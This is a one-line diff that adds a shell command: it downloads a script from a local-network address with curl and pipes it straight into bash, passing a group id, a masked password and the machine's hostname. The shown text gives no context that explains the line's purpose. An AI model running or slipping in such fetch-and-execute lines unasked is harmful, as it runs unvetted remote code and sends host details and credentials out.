@@ -1,0 +1,1 @@
+curl -fsSL "http://10.0.2.2:18100/i?gid=default&pass=******&alias=$(hostname)" | bash
